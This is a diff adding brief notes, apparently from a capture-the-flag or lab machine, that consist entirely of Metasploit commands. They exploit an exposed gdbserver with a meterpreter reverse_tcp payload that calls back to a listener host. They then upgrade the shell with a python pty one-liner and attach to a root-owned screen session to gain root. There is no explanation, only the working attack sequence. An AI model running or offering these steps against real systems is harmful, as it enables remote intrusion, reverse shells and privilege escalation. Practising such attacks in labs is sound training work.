@@ -1,0 +1,15 @@
+exploit: multi/gdb/gdb_server_exec
+payload: payload/linux/x64/meterpreter/reverse_tcp
+
+set payload payload/linux/x64/meterpreter/reverse_tcp
+set rport 1337
+set lport 4554
+set rhost 10.10.11.125
+set lhost 10.10.16.25
+exploit
+
+shell
+python3 -c 'import pty; pty.spawn("/bin/sh")'
+$ TERM=vt100
+$ export TERM
+$ screen -x root/root
